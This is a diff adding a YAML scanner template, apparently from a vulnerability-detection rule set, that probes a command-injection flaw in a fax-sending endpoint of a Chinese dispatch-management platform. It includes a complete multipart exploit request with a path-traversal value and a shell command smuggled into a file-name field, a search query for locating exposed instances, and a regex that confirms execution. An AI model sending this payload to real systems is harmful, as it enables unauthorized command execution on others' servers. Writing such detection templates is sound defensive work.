@@ -1,0 +1,132 @@
+Id:
+VulnIde: 'vuln-Tss-0987-2'
+Name: '福建科立讯通信有限公司指挥调度send_fax.php存在命令执行漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/custom/zx/fax/send_fax.php'
+    Headers: |-
+      Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryJpMyThWnAxbcBBQc
+    PostData: |-
+      ------WebKitFormBoundaryJpMyThWnAxbcBBQc
+      Content-Disposition: form-data; name="sendfile";filename="whoami.php";
+      Content-Type: text/plain
+      11111111111111111111
+      ------WebKitFormBoundaryJpMyThWnAxbcBBQc
+      Content-Disposition: form-data; name="fax_extention"
+      ../../../../../..
+      ------WebKitFormBoundaryJpMyThWnAxbcBBQc
+      Content-Disposition: form-data; name="fax_caller_id_name"
+      file
+      ------WebKitFormBoundaryJpMyThWnAxbcBBQc
+      Content-Disposition: form-data; name="fax_caller_id_number"
+      file
+      ------WebKitFormBoundaryJpMyThWnAxbcBBQc
+      Content-Disposition: form-data; name="fax_name"
+      ;echo `id`|tee 23333.txt;.pdf
+      ------WebKitFormBoundaryJpMyThWnAxbcBBQc--
+      - |
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: regex
+    ResponseIndex: -1
+    Target: body
+    Condition: match
+    Content: '(?i)uid=\d+\([^)]{0,32}\)\s+gid=\d+\([^)]{0,32}\)'
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Fofa语法
+
+  body="指挥调度管理平台"
+
+  Nuclei漏洞POC
+
+  id: zhihuidiaodu-send_fax-rce
+
+  info:
+
+  name: zhihuidiaodu-send_fax-rce
+
+  author: unknow
+
+  severity: critical
+
+  tags: zhihuidiaodu,rce
+
+  metadata: 
+
+  fofa-query: app="指挥调度管理平台"
+
+  verified: true
+
+  max-request: 2
+
+  http:
+
+  - raw:
+
+  - | 
+
+  POST /custom/zx/fax/send_fax.php HTTP/1.1
+
+  Host: 
+
+  User-Agent: Moziilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/108.0.0.0 Safari/537.36
+
+  Accept: */*
+
+  Accept-Encoding: gzip, deflate
+
+  Content-Length: 666
+
+  Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryJpMyThWnAxbcBBQc
+
+  User-Agent: Mozilla/5.0 (compatible; MSIE 6.0; Windows NT 5.0; Trident/4.0)
+
+  ------WebKitFormBoundaryJpMyThWnAxbcBBQc
+
+  Content-Disposition: form-data; name="sendfile";filename="whoami.php";
+
+  Content-Type: text/plain
+
+  11111111111111111111
+
+  ------WebKitFormBoundaryJpMyThWnAxbcBBQc
+
+  Content-Disposition: form-data; name="fax_extention"
+
+  ../../../../../..
+
+  ------WebKitFormBoundaryJpMyThWnAxbcBBQc
+
+  Content-Disposition: form-data; name="fax_caller_id_name"
+
+  file
+
+  ------WebKitFormBoundaryJpMyThWnAxbcBBQc
+
+  Content-Disposition: form-data; name="fax_caller_id_number"
+
+  file
+
+  ---
+  【判定依据】响应体出现 `id` 命令的完整输出结构 `uid=数字(用户名) gid=数字(组名)`——这是命令真的被执行并回显的硬证据。
+  【已知边界】已用正则限定到真实输出格式（裸 `uid=` 会被任意页面命中，故不用）；无回显的目标应改用反连（oob）类模版。
+  【语料来源】xsssql（xsssql/aid-40674）
+Solution: |-
+  禁止把用户输入拼接进命令执行函数（`system/exec/ProcessBuilder`）；使用参数数组形式调用、对输入做白名单校验；Web 进程降权运行。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://github.com/dontian122/POC'
+PocType: yaml
+PocNum: 1
+Hash: ""
